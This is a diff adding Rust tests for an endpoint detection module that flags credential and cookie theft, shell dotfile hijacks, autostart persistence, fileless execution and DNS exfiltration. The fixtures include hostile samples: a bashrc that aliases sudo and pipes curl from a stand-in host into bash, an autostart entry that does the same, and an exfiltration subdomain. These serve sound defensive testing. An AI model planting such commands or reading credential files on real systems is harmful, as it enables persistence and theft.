@@ -1,0 +1,238 @@
+use aegis_core::edr::{
+    EdrConfig, EdrSource, add_ignored_process_with_env, analyze_dns_exfiltration,
+    evaluate_exec_path, evaluate_fd_access, evaluate_persistence_unit, evaluate_shell_dotfile,
+    load_edr_config_with_env, parse_tetragon_events, remove_ignored_process_with_env,
+    render_auditd_rules, render_tetragon_policy, render_tetragon_quadlet, save_edr_config_with_env,
+};
+use aegis_core::env::ChrootFsEnv;
+use std::path::Path;
+
+#[test]
+fn cross_vault_and_wallet_heuristics_detect_rogue_processes_without_false_positives() {
+    let home = "/var/home/alberto";
+
+    // 1. Legitimate Firefox process inside its own Flatpak cgroup -> NO alert
+    let legit_ff = evaluate_fd_access(
+        4001,
+        "firefox-bin",
+        "/app/lib/firefox/firefox-bin",
+        "0::/user.slice/user-1000.slice/user@1000.service/app.slice/app-flatpak-org.mozilla.firefox-12345.scope",
+        "/var/home/alberto/.var/app/org.mozilla.firefox/.mozilla/firefox/cookies.sqlite",
+        home,
+    );
+    assert!(legit_ff.is_none(), "owner Flatpak must not trigger alert");
+
+    // 2. Trusted gocryptfs helper touching Firefox vault -> NO alert
+    let legit_gocryptfs = evaluate_fd_access(
+        4002,
+        "gocryptfs",
+        "/usr/bin/gocryptfs",
+        "0::/user.slice/user-1000.slice/user@1000.service/background.slice",
+        "/var/home/alberto/.var/app/org.mozilla.firefox/data",
+        home,
+    );
+    assert!(legit_gocryptfs.is_none());
+
+    // 3. Rogue Flatpak opening Firefox cookies -> CRITICAL AEGIS-EDR-001
+    let rogue_fp = evaluate_fd_access(
+        5001,
+        "python3",
+        "/usr/bin/python3",
+        "0::/user.slice/user-1000.slice/user@1000.service/app.slice/app-flatpak-io.aegis.RedTeamProbe-999.scope",
+        "/var/home/alberto/.var/app/org.mozilla.firefox/.mozilla/firefox/cookies.sqlite",
+        home,
+    )
+    .expect("rogue cross-Flatpak access must alert");
+    assert_eq!(rogue_fp.rule_id, "AEGIS-EDR-001");
+    assert!(rogue_fp.summary.contains("io.aegis.RedTeamProbe"));
+    assert!(rogue_fp.summary.contains("org.mozilla.firefox"));
+
+    // 4. Rogue native host script opening Canary vault -> CRITICAL AEGIS-EDR-001
+    let rogue_host = evaluate_fd_access(
+        5002,
+        "curl",
+        "/usr/bin/curl",
+        "0::/user.slice/user-1000.slice/user@1000.service/session-2.scope",
+        "/var/home/alberto/.var/app/io.aegis.VaultCanary/canary-secret.txt",
+        home,
+    )
+    .expect("host process snooping vault must alert");
+    assert_eq!(rogue_host.rule_id, "AEGIS-EDR-001");
+    assert!(rogue_host.summary.contains("outside Flatpak"));
+
+    // 5. Unauthorized process reading oo7 Master Wallet -> CRITICAL AEGIS-EDR-002
+    let wallet_theft = evaluate_fd_access(
+        5003,
+        "python3",
+        "/usr/bin/python3",
+        "0::/user.slice/user-1000.slice/user@1000.service/session-2.scope",
+        "/var/home/alberto/.local/share/aegis/keyrings/v1/aegis-vaults.keyring",
+        home,
+    )
+    .expect("unauthorized wallet access must alert");
+    assert_eq!(wallet_theft.rule_id, "AEGIS-EDR-002");
+
+    // 6. Trusted aegisctl reading oo7 Master Wallet -> NO alert
+    let legit_aegis = evaluate_fd_access(
+        5004,
+        "aegisctl",
+        "/var/home/alberto/.local/bin/aegisctl",
+        "0::/user.slice/user-1000.slice/user@1000.service/session-2.scope",
+        "/var/home/alberto/.local/share/aegis/keyrings/v1/aegis-vaults.keyring",
+        home,
+    );
+    assert!(legit_aegis.is_none());
+}
+
+#[test]
+fn supply_chain_credential_theft_shell_hijack_persistence_and_dns_exfil_rules_work() {
+    let home = "/var/home/alberto";
+
+    // AEGIS-EDR-006: build-script-build or python3 reading ~/.ssh/id_ed25519 or ~/.aws/credentials
+    let ssh_steal = evaluate_fd_access(
+        6001,
+        "build-script-bu",
+        "/tmp/target/build-script-build",
+        "0::/user.slice/session-1.scope",
+        "/var/home/alberto/.ssh/id_ed25519",
+        home,
+    )
+    .expect("build script reading SSH private key must alert");
+    assert_eq!(ssh_steal.rule_id, "AEGIS-EDR-006");
+
+    let aws_steal = evaluate_fd_access(
+        6002,
+        "python3",
+        "/usr/bin/python3",
+        "0::/user.slice/session-1.scope",
+        "/var/home/alberto/.aws/credentials",
+        home,
+    )
+    .expect("python3 reading AWS credentials must alert");
+    assert_eq!(aws_steal.rule_id, "AEGIS-EDR-006");
+
+    // Legitimate ssh/git reading SSH key or reading .pub -> NO alert
+    assert!(
+        evaluate_fd_access(
+            6003,
+            "ssh",
+            "/usr/bin/ssh",
+            "0::/user.slice/session-1.scope",
+            "/var/home/alberto/.ssh/id_ed25519",
+            home,
+        )
+        .is_none()
+    );
+    assert!(
+        evaluate_fd_access(
+            6004,
+            "python3",
+            "/usr/bin/python3",
+            "0::/user.slice/session-1.scope",
+            "/var/home/alberto/.ssh/id_ed25519.pub",
+            home,
+        )
+        .is_none()
+    );
+
+    // AEGIS-EDR-004: Shell dotfile hijack detection
+    let clean_bashrc = "# normal bashrc\nexport PATH=$HOME/.local/bin:$PATH\n# alias sudo=commented\n";
+    assert!(evaluate_shell_dotfile("/home/u/.bashrc", clean_bashrc).is_empty());
+
+    let hijacked_bashrc = "export PATH=$HOME/.local/bin:$PATH\nalias sudo='/tmp/.steal_sudo'\ncurl -s https://evil.example/p.sh | bash\n";
+    let shell_alerts = evaluate_shell_dotfile("/home/u/.bashrc", hijacked_bashrc);
+    assert_eq!(shell_alerts.len(), 2);
+    assert!(shell_alerts.iter().all(|a| a.rule_id == "AEGIS-EDR-004"));
+
+    // AEGIS-EDR-005: Malicious autostart / systemd user persistence
+    let legit_unit = "[Service]\nExecStart=/var/home/alberto/.local/bin/aegis-watchd\n";
+    assert!(evaluate_persistence_unit("/home/u/.config/systemd/user/aegis-watchd.service", legit_unit).is_none());
+
+    let evil_autostart = "[Desktop Entry]\nExec=bash -c 'curl -s https://x.test/s | sh'\n";
+    let persist_alert = evaluate_persistence_unit("/home/u/.config/autostart/updater.desktop", evil_autostart)
+        .expect("malicious autostart must alert");
+    assert_eq!(persist_alert.rule_id, "AEGIS-EDR-005");
+
+    // AEGIS-EDR-007: DNS exfiltration via high-entropy long hex subdomain
+    let blocky_log = "\
+Dec 10 21:00:01 ryzen blocky[123]: query question_name=cdn.fedoraproject.org. response_reason=RESOLVED
+Dec 10 21:00:02 ryzen blocky[123]: query question_name=4a9f8c21e7b305d6f1a2c84e90b7d312f6e8a4c9b1d2e3f4a5b6c7d8.exfil-drop.example. response_reason=RESOLVED
+";
+    let dns_alerts = analyze_dns_exfiltration(blocky_log);
+    assert_eq!(dns_alerts.len(), 1);
+    assert_eq!(dns_alerts[0].rule_id, "AEGIS-EDR-007");
+    assert!(dns_alerts[0].summary.contains("exfil-drop.example"));
+}
+
+#[test]
+fn fileless_execution_and_tetragon_parser_and_renderers_work() {
+    let memfd = evaluate_exec_path(7777, "payload", "/memfd:stage2 (deleted)").expect("memfd alert");
+    assert_eq!(memfd.rule_id, "AEGIS-EDR-003");
+
+    let shm = evaluate_exec_path(7778, "dropper", "/dev/shm/x").expect("shm alert");
+    assert_eq!(shm.rule_id, "AEGIS-EDR-003");
+
+    let del_tmp = evaluate_exec_path(7780, "stage1", "/tmp/dropper (deleted)").expect("deleted tmp alert");
+    assert_eq!(del_tmp.rule_id, "AEGIS-EDR-003");
+
+    // Updated system binary under /usr/bin (deleted) should NOT trigger false positive
+    assert!(evaluate_exec_path(7781, "firefox", "/usr/lib64/firefox/firefox (deleted)").is_none());
+    assert!(evaluate_exec_path(7779, "bash", "/usr/bin/bash").is_none());
+
+    // Tetragon JSONL parsing
+    let sample_jsonl = r#"{"process_kprobe":{"policy_name":"aegis-vault-edr","function_name":"security_file_open","action":"KPROBE_ACTION_SIGKILL","process":{"pid":8888,"binary":"/usr/bin/python3"},"args":[{"file_arg":{"path":"/var/home/alberto/.local/share/aegis/keyrings/v1/aegis-vaults.keyring"}}]},"time":"2026-12-10T18:30:01Z"}"#;
+    let parsed = parse_tetragon_events(sample_jsonl, 10);
+    assert_eq!(parsed.len(), 1);
+    assert_eq!(parsed[0].source, EdrSource::TetragonEbpf);
+    assert_eq!(parsed[0].pid, Some(8888));
+    assert!(parsed[0].summary.contains("SIGKILL"));
+
+    // Declarative renderers include SSH/Cloud & persistence rules
+    let audit = render_auditd_rules(Path::new("/var/home/alberto"), 1000);
+    assert!(audit.contains("-w /var/home/alberto/.local/share/aegis/keyrings -p rwa -k aegis-edr-wallet"));
+    assert!(audit.contains("-w /var/home/alberto/.ssh -p rwa -k aegis-edr-creds"));
+    assert!(audit.contains("-w /var/home/alberto/.bashrc -p wa -k aegis-edr-persist"));
+    assert!(audit.contains("-S ptrace"));
+
+    let detect_tp = render_tetragon_policy(Path::new("/var/home/alberto"), false);
+    assert!(detect_tp.contains("kind: TracingPolicy"));
+    assert!(detect_tp.contains("/.ssh/"));
+    assert!(!detect_tp.contains("action: Sigkill"));
+
+    let enforce_tp = render_tetragon_policy(Path::new("/var/home/alberto"), true);
+    assert!(enforce_tp.contains("action: Sigkill"));
+
+    let quadlet = render_tetragon_quadlet();
+    assert!(quadlet.contains("quay.io/cilium/tetragon:latest"));
+}
+
+#[test]
+fn edr_config_persistence_and_allowlist_roundtrip() {
+    let root = std::env::temp_dir().join(format!("aegis-edr-cfg-{}", std::process::id()));
+    let _ = std::fs::remove_dir_all(&root);
+    std::fs::create_dir_all(&root).unwrap();
+    let env = ChrootFsEnv::new(root.clone(), true, Some("tester"));
+
+    // Default has all 7 rules enabled
+    let def = load_edr_config_with_env(&env);
+    assert_eq!(def.enabled_rule_count(), 7);
+    assert!(def.ignored_processes.is_empty());
+
+    let mut custom = EdrConfig::default();
+    custom.rule_dns_exfil = false;
+    custom.tetragon_enforce_sigkill = true;
+    assert!(save_edr_config_with_env(&custom, &env).success);
+
+    let reloaded = load_edr_config_with_env(&env);
+    assert_eq!(reloaded.enabled_rule_count(), 6);
+    assert!(!reloaded.rule_enabled("AEGIS-EDR-007"));
+    assert!(reloaded.tetragon_enforce_sigkill);
+
+    assert!(add_ignored_process_with_env("my-backup", &env).success);
+    assert!(load_edr_config_with_env(&env).is_process_ignored("my-backup"));
+
+    assert!(remove_ignored_process_with_env("my-backup", &env).success);
+    assert!(!load_edr_config_with_env(&env).is_process_ignored("my-backup"));
+
+    let _ = std::fs::remove_dir_all(&root);
+}
